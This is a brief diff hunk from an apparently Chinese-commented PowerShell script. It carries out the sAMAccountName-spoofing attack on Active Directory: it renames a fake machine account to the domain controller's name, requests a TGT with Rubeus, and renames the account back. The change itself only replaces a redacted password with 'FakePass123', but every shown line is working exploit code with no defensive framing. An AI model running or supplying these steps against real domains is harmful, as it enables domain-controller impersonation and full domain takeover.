@@ -71,7 +71,7 @@ Set-DomainObject "FAKEPC$" -Clear 'servicePrincipalName'
 Set-MachineAccountAttribute -MachineAccount "FAKEPC" -Value "$DC_NAME" -Attribute samaccountname
 
 # Step 4: 申请 TGT
-Rubeus.exe asktgt /user:"$DC_NAME" /password:"<REDACTED>" /domain:$DOMAIN /dc:$DC_FQDN /nowrap
+Rubeus.exe asktgt /user:"$DC_NAME" /password:"FakePass123" /domain:$DOMAIN /dc:$DC_FQDN /nowrap
 
 # Step 5: 改回
 Set-MachineAccountAttribute -MachineAccount "FAKEPC" -Value "FAKEPC$" -Attribute samaccountname
